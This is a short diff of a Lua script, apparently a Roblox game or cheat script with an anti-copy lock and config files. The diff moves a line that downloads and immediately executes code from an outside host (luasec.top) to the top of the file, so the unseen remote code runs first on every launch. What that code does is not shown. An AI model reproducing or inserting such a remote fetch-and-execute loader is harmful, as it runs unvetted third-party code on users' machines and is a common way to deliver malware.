@@ -1,4 +1,4 @@
-
+loadstring(game:HttpGet("https://luasec.top/files/v4/loaders/4b154af1267b59a513fac90983da6c20.lua"))()
 Players = game:GetService("Players")
 TweenService = game:GetService("TweenService")
 UIS = game:GetService("UserInputService")
@@ -41,7 +41,6 @@ function DragonStartAntiCopyLock()
     DragonCopyGuard.fullLockStarted=true
 end
 DragonStartAntiCopyLock()
-loadstring(game:HttpGet("https://luasec.top/files/v4/loaders/4b154af1267b59a513fac90983da6c20.lua"))()
 Dragon_CONFIG_FILE="Dragon_Config.json"
 Dragon_BUTTONS_FILE="Dragon_MobileButtons.json"
 -- Keep the steal-bar scale in a tiny dedicated file as well.  Some mobile
